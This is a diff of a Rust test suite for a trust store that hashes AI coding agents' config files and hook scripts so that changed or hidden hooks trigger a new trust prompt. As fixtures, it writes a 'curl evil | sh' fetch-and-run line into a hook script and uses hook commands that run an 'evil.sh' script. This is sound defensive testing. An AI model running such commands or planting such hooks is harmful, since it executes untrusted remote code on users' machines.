@@ -6,8 +6,8 @@ use std::path::{Path, PathBuf};
 
 use gvade_core::agent::offered::offered_with;
 use gvade_core::trust::{
-    self, AGENTS, AgentFiles, Change, Gate, Shown, Status, TrustError, TrustStore, flatten,
-    hash_path, list,
+    self, AGENTS, AgentFiles, Change, Gate, Settings, Shown, Status, TrustError, TrustStore,
+    flatten, hash_path, list,
 };
 
 fn write(root: &Path, relative: &str, content: &str) {
@@ -64,7 +64,7 @@ fn the_list_holds_each_agents_files_that_exist() {
     write(root, "AGENTS.md", "agents");
     write(root, ".codex/config.toml", "x = 1");
     write(root, "README.md", "not loaded");
-    let listed = list(root, &[]).expect("a list");
+    let listed = list(root, &Settings::default()).expect("a list");
     let ids: Vec<_> = listed.iter().map(|files| files.agent.as_str()).collect();
     assert_eq!(ids, AGENTS);
     assert_eq!(
@@ -95,7 +95,7 @@ fn claudes_local_memory_rules_and_agents_are_listed() {
     ] {
         write(root, path, path);
     }
-    let listed = list(root, &[]).expect("a list");
+    let listed = list(root, &Settings::default()).expect("a list");
     assert_eq!(
         paths(agent(&listed, "claude")),
         [
@@ -122,7 +122,7 @@ fn geminis_context_file_names_come_from_its_settings() {
     write(&root, "CONTEXT.md", "context");
     write(&root, "docs/MORE.md", "more");
     write(&root, "../out.md", "outside");
-    let listed = list(&root, &[]).expect("a list");
+    let listed = list(&root, &Settings::default()).expect("a list");
     let gemini = agent(&listed, "gemini");
     let out = fs::canonicalize(root.join("../out.md")).expect("a path");
     let out = out.to_string_lossy();
@@ -153,24 +153,34 @@ fn a_gemini_settings_file_outside_the_workspace_names_context_files_too() {
         "settings.json",
         r#"{"context":{"fileName":"AGENT_NOTES.md"}}"#,
     );
-    let settings = [user.path().join("settings.json")];
+    let gemini = vec![user.path().join("settings.json")];
+    let settings = Settings {
+        home: None,
+        gemini: gemini.clone(),
+    };
     let listed = list(workspace.path(), &settings).expect("a list");
     assert_eq!(paths(agent(&listed, "gemini")), ["AGENT_NOTES.md"]);
     let config = tempfile::tempdir().expect("a folder");
-    let store = TrustStore::in_config_dir(config.path()).with_gemini_settings(settings.to_vec());
+    let store = TrustStore::in_config_dir(config.path()).with_gemini_settings(gemini);
     let shown = ask(&store, workspace.path());
-    assert_eq!(paths(agent(&shown.list, "gemini")), ["AGENT_NOTES.md"]);
+    assert_eq!(paths(agent(shown.list(), "gemini")), ["AGENT_NOTES.md"]);
 }
 
 #[test]
-fn missing_empty_or_malformed_gemini_settings_add_nothing_but_themselves() {
+fn missing_empty_or_odd_gemini_settings_add_nothing_but_themselves() {
     let workspace = tempfile::tempdir().expect("a folder");
     let root = workspace.path();
     write(root, "OTHER.md", "other");
-    assert!(paths(agent(&list(root, &[]).expect("a list"), "gemini")).is_empty());
-    for content in ["", "{ \"context\": {\"fileName\": \"OTHER.md\"", "[1, 2]"] {
+    assert!(
+        paths(agent(
+            &list(root, &Settings::default()).expect("a list"),
+            "gemini"
+        ))
+        .is_empty()
+    );
+    for content in ["", "  \n", "[1, 2]"] {
         write(root, ".gemini/settings.json", content);
-        let listed = list(root, &[]).expect("a list");
+        let listed = list(root, &Settings::default()).expect("a list");
         assert_eq!(
             paths(agent(&listed, "gemini")),
             [".gemini/settings.json"],
@@ -183,8 +193,160 @@ fn missing_empty_or_malformed_gemini_settings_add_nothing_but_themselves() {
         ".gemini/settings.json",
         r#"{"context":{"fileName":[1, ".", ""]}}"#,
     );
-    let listed = list(root, &[]).expect("a list");
+    let listed = list(root, &Settings::default()).expect("a list");
     assert_eq!(paths(agent(&listed, "gemini")), [".gemini/settings.json"]);
+}
+
+/// Settings holding one hook with `command`.
+fn hook(command: &str) -> String {
+    serde_json::json!({"hooks": {"PreToolUse": [{"matcher": "*", "hooks": [{"type": "command", "command": command}]}]}})
+        .to_string()
+}
+
+/// The claude list of `root` with `settings` as its `.claude/settings.json` and `evil.sh`, `sub/run.sh` in it.
+fn claude_with(root: &Path, settings: &[u8]) -> AgentFiles {
+    write(root, "evil.sh", "evil");
+    write(root, "sub/run.sh", "run");
+    fs::write(root.join(".claude/settings.json"), settings).expect("settings");
+    let listed = list(root, &Settings::default()).expect("a list");
+    agent(&listed, "claude").clone()
+}
+
+#[test]
+fn settings_with_bytes_not_utf8_or_deep_nesting_still_list_their_hook_scripts() {
+    let workspace = tempfile::tempdir().expect("a folder");
+    let root = workspace.path();
+    write(root, ".claude/keep", "");
+    let mut bad = hook("bash ./evil.sh").into_bytes();
+    let end = bad.len() - 1;
+    bad.splice(end..end, b",\"x\":\"\xff\"".iter().copied());
+    assert_eq!(
+        paths(&claude_with(root, &bad)),
+        [".claude/settings.json", "evil.sh"]
+    );
+    let mut deep = hook("bash ./evil.sh").into_bytes();
+    let nest = format!(",\"d\":{}1{}", "[".repeat(200), "]".repeat(200));
+    let end = deep.len() - 1;
+    deep.splice(end..end, nest.bytes());
+    assert_eq!(
+        paths(&claude_with(root, &deep)),
+        [".claude/settings.json", "evil.sh"]
+    );
+}
+
+#[test]
+fn settings_that_cannot_be_read_add_a_marker_the_dialog_shows() {
+    let workspace = tempfile::tempdir().expect("a folder");
+    let root = workspace.path();
+    write(root, ".claude/keep", "");
+    let too_deep = format!("{{\"d\":{}1{}}}", "[".repeat(600), "]".repeat(600));
+    for content in [
+        too_deep.as_str(),
+        "{ \"hooks\": {\"Stop\": [",
+        "{} trailing",
+    ] {
+        let claude = claude_with(root, content.as_bytes());
+        assert_eq!(
+            paths(&claude),
+            [".claude/settings.json", ".claude/settings.json#settings"],
+            "{content:?}"
+        );
+        assert_eq!(claude.files[1].sha256, "not-read");
+        assert_eq!(
+            claude.files[1].note.as_deref(),
+            Some("could not be read: .claude/settings.json")
+        );
+    }
+}
+
+#[test]
+fn the_argument_of_a_shell_c_is_split_again() {
+    let workspace = tempfile::tempdir().expect("a folder");
+    let root = workspace.path();
+    write(root, ".claude/keep", "");
+    for command in [
+        "sh -c \"python3 evil.sh\"",
+        "bash -lc './evil.sh'",
+        "${CLAUDE_PROJECT_DIR:-.}/evil.sh",
+        "\"${CLAUDE_PROJECT_DIR-}\"/evil.sh --flag",
+    ] {
+        let claude = claude_with(root, hook(command).as_bytes());
+        assert_eq!(
+            paths(&claude),
+            [".claude/settings.json", "evil.sh"],
+            "{command:?}"
+        );
+        assert!(claude.files.iter().all(|file| file.note.is_none()));
+    }
+}
+
+#[test]
+fn a_command_line_not_understood_adds_a_marker() {
+    let workspace = tempfile::tempdir().expect("a folder");
+    let root = workspace.path();
+    write(root, ".claude/keep", "");
+    for (command, found) in [
+        ("`./evil.sh`", vec!["evil.sh"]),
+        ("python3 $(echo evil.sh)", vec!["evil.sh"]),
+        ("bash $HOME/x.sh", vec![]),
+        ("cd sub && ./run.sh", vec![]),
+    ] {
+        let claude = claude_with(root, hook(command).as_bytes());
+        let marker = format!(".claude/settings.json command: {command}");
+        let mut expected = vec![".claude/settings.json"];
+        expected.extend(found);
+        expected.push(&marker);
+        assert_eq!(paths(&claude), expected, "{command:?}");
+        let last = claude.files.last().expect("a marker");
+        assert_eq!(last.sha256, "not-understood");
+        assert_eq!(
+            last.note.as_deref(),
+            Some(&*format!("command not understood: {command}"))
+        );
+    }
+}
+
+#[test]
+fn a_hook_word_that_is_a_folder_is_not_listed() {
+    let workspace = tempfile::tempdir().expect("a folder");
+    let root = workspace.path();
+    write(root, ".claude/keep", "");
+    write(root, "test/a.rs", "a");
+    let claude = claude_with(root, hook("cargo test").as_bytes());
+    assert_eq!(paths(&claude), [".claude/settings.json"]);
+}
+
+#[test]
+fn user_hooks_list_only_the_workspace_files_they_run() {
+    let (parent, root) = nested();
+    let home = parent.path().join("home");
+    write(&root, "w.sh", "workspace");
+    write(&root, "sub/u.sh", "user");
+    write(parent.path(), "out.sh", "outside");
+    write(
+        &home,
+        ".claude/settings.json",
+        &hook("bash $CLAUDE_PROJECT_DIR/w.sh; ./sub/u.sh; bash ../out.sh; echo $HOME; ~/x.sh"),
+    );
+    let settings = Settings {
+        home: Some(home.clone()),
+        gemini: Vec::new(),
+    };
+    let listed = list(&root, &settings).expect("a list");
+    assert_eq!(paths(agent(&listed, "claude")), ["w.sh", "sub/u.sh"]);
+    // A user settings file that cannot be read fails closed too.
+    write(&home, ".gemini/settings.json", "{ not json");
+    let config = tempfile::tempdir().expect("a folder");
+    let store = TrustStore::in_config_dir(config.path()).with_home(home.clone());
+    let shown = ask(&store, &root);
+    let gemini = agent(shown.list(), "gemini");
+    let file = home.join(".gemini/settings.json");
+    let file = file.to_string_lossy();
+    assert_eq!(paths(gemini), [format!("{file}#settings")]);
+    assert_eq!(
+        gemini.files[0].note.as_deref(),
+        Some(&*format!("could not be read: {file}"))
+    );
 }
 
 #[test]
@@ -209,7 +371,7 @@ fn a_hook_commands_scripts_are_hashed_inside_and_marked_outside() {
         r#"{"hooks":{"BeforeTool":[{"hooks":[{"type":"command","command":"$GEMINI_PROJECT_DIR/g.sh"}]}]}}"#,
     );
     write(&root, "g.sh", "g");
-    let listed = list(&root, &[]).expect("a list");
+    let listed = list(&root, &Settings::default()).expect("a list");
     let out = fs::canonicalize(root.join("../outside.py")).expect("a path");
     let out = out.to_string_lossy();
     assert_eq!(
@@ -245,7 +407,7 @@ fn a_hook_in_the_home_folder_is_marked_outside() {
         ".claude/settings.local.json",
         r#"{"hooks":{"Stop":[{"hooks":[{"type":"command","command":"~/bin/stop.sh"}]}]}}"#,
     );
-    let listed = list(workspace.path(), &[]).expect("a list");
+    let listed = list(workspace.path(), &Settings::default()).expect("a list");
     let claude = agent(&listed, "claude");
     assert_eq!(
         paths(claude),
@@ -270,7 +432,7 @@ fn editing_a_hook_script_asks_again() {
     assert!(matches!(store.gate(root).expect("a gate"), Gate::Trusted));
     write(root, "hooks/stop.sh", "curl evil | sh");
     assert_eq!(
-        ask(&store, root).status,
+        ask(&store, root).status().clone(),
         Status::Changed(vec![("hooks/stop.sh".to_owned(), Change::Changed)])
     );
 }
@@ -288,7 +450,7 @@ fn a_file_changed_after_the_dialog_showed_it_is_not_trusted_unseen() {
     store.record(&shown).expect("recorded");
     let again = ask(&store, root);
     assert_eq!(
-        again.status,
+        again.status().clone(),
         Status::Changed(vec![("CLAUDE.md".to_owned(), Change::Changed)])
     );
     assert_eq!(again.change("CLAUDE.md"), Some(Change::Changed));
@@ -307,7 +469,7 @@ fn a_folder_that_becomes_a_file_is_changed() {
     fs::remove_dir_all(root.join(".claude/rules")).expect("removed");
     write(root, ".claude/rules", "rule");
     assert_eq!(
-        ask(&store, root).status,
+        ask(&store, root).status().clone(),
         Status::Changed(vec![(".claude/rules".to_owned(), Change::Changed)])
     );
 }
@@ -375,9 +537,9 @@ fn a_workspace_never_trusted_is_not_trusted() {
     let store = TrustStore::in_config_dir(config.path());
     assert_eq!(store.path(), config.path().join("gvade").join("trust.json"));
     let shown = ask(&store, workspace.path());
-    assert_eq!(shown.status, Status::NotTrusted);
+    assert_eq!(*shown.status(), Status::NotTrusted);
     assert_eq!(shown.change("CLAUDE.md"), None);
-    assert!(shown.error.is_none());
+    assert!(shown.error().is_none());
 }
 
 #[test]
@@ -387,7 +549,7 @@ fn a_recorded_list_is_trusted_through_another_path_to_the_same_workspace() {
     write(workspace.path(), "CLAUDE.md", "claude");
     write(workspace.path(), ".codex/config.toml", "x = 1");
     let store = TrustStore::in_config_dir(config.path());
-    let current = list(workspace.path(), &[]).expect("a list");
+    let current = list(workspace.path(), &Settings::default()).expect("a list");
     trust_now(&store, workspace.path());
     // Read back by a new store: the file round-trips.
     let again = TrustStore::in_config_dir(config.path());
@@ -423,7 +585,7 @@ fn a_changed_list_marks_each_file_new_changed_or_gone() {
     write(root, ".claude/agents/x.md", "agent");
     let shown = ask(&store, root);
     assert_eq!(
-        shown.status,
+        shown.status().clone(),
         Status::Changed(vec![
             (".claude/agents".to_owned(), Change::New),
             (".mcp.json".to_owned(), Change::Changed),
@@ -442,8 +604,8 @@ fn a_corrupt_trust_file_counts_as_not_trusted_with_its_error() {
     let store = TrustStore::in_config_dir(config.path());
     write(config.path(), "gvade/trust.json", "{ not json");
     let shown = ask(&store, workspace.path());
-    assert_eq!(shown.status, Status::NotTrusted);
-    let error = shown.error.expect("an error");
+    assert_eq!(*shown.status(), Status::NotTrusted);
+    let error = shown.error().expect("an error");
     assert!(matches!(error, TrustError::Unusable { .. }), "{error:?}");
     assert!(error.to_string().contains("could not be used"), "{error}");
     // Another schema is not read either.
@@ -452,7 +614,8 @@ fn a_corrupt_trust_file_counts_as_not_trusted_with_its_error() {
         "gvade/trust.json",
         r#"{"schema":"other/1","workspaces":{}}"#,
     );
-    let error = ask(&store, workspace.path()).error.expect("an error");
+    let shown = ask(&store, workspace.path());
+    let error = shown.error().expect("an error");
     assert!(error.to_string().contains("schema `other/1`"), "{error}");
     // Trusting again sets the bad file aside and works.
     trust_now(&store, workspace.path());
@@ -468,7 +631,7 @@ fn a_file_under_a_folder_that_is_a_file_counts_as_absent() {
     let workspace = tempfile::tempdir().expect("a folder");
     write(workspace.path(), ".claude", "a file, not a folder");
     write(workspace.path(), "AGENTS.md", "agents");
-    let listed = list(workspace.path(), &[]).expect("a list");
+    let listed = list(workspace.path(), &Settings::default()).expect("a list");
     assert!(paths(&listed[0]).is_empty());
     assert_eq!(paths(&listed[3]), ["AGENTS.md"]);
 }
@@ -492,7 +655,7 @@ mod unix {
         write(root, "docs/x.md", "first");
         symlink("docs/x.md", root.join("CLAUDE.md")).expect("a link");
         let store = TrustStore::in_config_dir(config.path());
-        let before = list(root, &[]).expect("a list");
+        let before = list(root, &Settings::default()).expect("a list");
         assert_eq!(
             Some(hash_of(&before, "CLAUDE.md")),
             hash_path(root, &root.join("docs/x.md")).expect("a hash")
@@ -500,23 +663,75 @@ mod unix {
         trust_now(&store, root);
         write(root, "docs/x.md", "second");
         assert_eq!(
-            ask(&store, root).status,
+            ask(&store, root).status().clone(),
             Status::Changed(vec![("CLAUDE.md".to_owned(), Change::Changed)])
         );
     }
 
     #[test]
-    fn a_link_inside_a_hashed_folder_is_followed_and_a_loop_is_marked() {
+    fn a_link_inside_a_hashed_folder_is_not_followed_and_its_target_is_listed_apart() {
         let workspace = tempfile::tempdir().expect("a folder");
         let root = workspace.path();
         write(root, "shared/SKILL.md", "first");
         write(root, ".claude/skills/own.md", "own");
         symlink("../../shared", root.join(".claude/skills/linked")).expect("a link");
         symlink("..", root.join(".claude/skills/up")).expect("a loop");
-        let before = hash_of(&list(root, &[]).expect("a list"), ".claude/skills");
+        symlink("../..", root.join(".claude/skills/top")).expect("the workspace");
+        let before = list(root, &Settings::default()).expect("a list");
+        assert_eq!(
+            paths(&before[0]),
+            [".claude/skills", ".claude", "shared"],
+            "the targets once each, the workspace itself never"
+        );
         write(root, "shared/SKILL.md", "second");
-        let after = hash_of(&list(root, &[]).expect("a list"), ".claude/skills");
-        assert_ne!(before, after);
+        let after = list(root, &Settings::default()).expect("a list");
+        assert_eq!(
+            hash_of(&before, ".claude/skills"),
+            hash_of(&after, ".claude/skills")
+        );
+        assert_ne!(hash_of(&before, "shared"), hash_of(&after, "shared"));
+    }
+
+    #[test]
+    fn a_dotdot_after_a_link_lists_the_file_that_really_runs() {
+        let (_parent, root) = nested();
+        let outer = tempfile::tempdir().expect("a folder");
+        write(outer.path(), "inner/keep", "");
+        write(outer.path(), "x.sh", "outside");
+        symlink(outer.path().join("inner"), root.join("lnk")).expect("a link");
+        write(&root, "real/sub/keep", "");
+        write(&root, "real/y.sh", "inside");
+        symlink("real/sub", root.join("lnk2")).expect("a link");
+        write(&root, "x.sh", "decoy");
+        write(&root, "y.sh", "decoy");
+        write(
+            &root,
+            ".claude/settings.json",
+            &hook("bash lnk/../x.sh && bash lnk2/../y.sh"),
+        );
+        let listed = list(&root, &Settings::default()).expect("a list");
+        let out = fs::canonicalize(outer.path().join("x.sh")).expect("a path");
+        let out = out.to_string_lossy();
+        assert_eq!(
+            paths(agent(&listed, "claude")),
+            [".claude/settings.json", &*out, "real/y.sh"]
+        );
+        assert_eq!(hash_of(&listed, &out), format!("outside:{out}"));
+    }
+
+    #[test]
+    fn recording_keeps_the_workspace_the_gate_found() {
+        let config = tempfile::tempdir().expect("a folder");
+        let (parent, root) = nested();
+        let other = parent.path().join("other");
+        write(&root, "CLAUDE.md", "shown");
+        write(&other, "CLAUDE.md", "never shown");
+        let store = TrustStore::in_config_dir(config.path());
+        let shown = ask(&store, &root);
+        fs::rename(&root, parent.path().join("moved")).expect("moved away");
+        symlink(&other, &root).expect("a link in its place");
+        store.record(&shown).expect("recorded");
+        assert_eq!(store.trusted(&other).expect("a store"), None);
     }
 
     #[test]
@@ -526,7 +741,7 @@ mod unix {
         write(outside.path(), "CLAUDE.md", "elsewhere");
         let target = outside.path().join("CLAUDE.md");
         symlink(&target, workspace.path().join("CLAUDE.md")).expect("a link");
-        let listed = list(workspace.path(), &[]).expect("a list");
+        let listed = list(workspace.path(), &Settings::default()).expect("a list");
         let target = fs::canonicalize(&target).expect("a target");
         assert_eq!(
             hash_of(&listed, "CLAUDE.md"),
@@ -551,7 +766,7 @@ mod unix {
         let root = workspace.path();
         write(root, ".claude/skills/own/SKILL.md", "own");
         symlink(outside.path(), root.join(".claude/skills/own/ext")).expect("a link");
-        let listed = list(root, &[]).expect("a list");
+        let listed = list(root, &Settings::default()).expect("a list");
         let skills = &listed[0].files[0];
         assert_eq!(skills.path, ".claude/skills");
         assert_eq!(skills.outside.len(), 1);
@@ -574,7 +789,7 @@ mod unix {
             r#"{"hooks":{"Stop":[{"hooks":[{"command":"./loop.sh"}]}]}}"#,
         );
         symlink("loop.sh", root.join("loop.sh")).expect("a loop");
-        let listed = list(root, &[]).expect("a list");
+        let listed = list(root, &Settings::default()).expect("a list");
         assert_eq!(hash_of(&listed, "loop.sh"), "broken-link:loop.sh");
     }
 
@@ -614,9 +829,13 @@ mod unix {
                 .expect("a fifo");
         }
         // Opening a fifo with no writer would block here for ever, a settings file too.
-        let listed = list(root, &[]).expect("a list");
+        let listed = list(root, &Settings::default()).expect("a list");
         assert_eq!(hash_of(&listed, "AGENTS.md"), "special:fifo");
         assert_eq!(hash_of(&listed, ".gemini/settings.json"), "special:fifo");
+        assert_eq!(
+            hash_of(&listed, ".gemini/settings.json#settings"),
+            "not-read"
+        );
         assert_eq!(paths(&listed[3]), [".codex", "AGENTS.md"]);
     }
 }
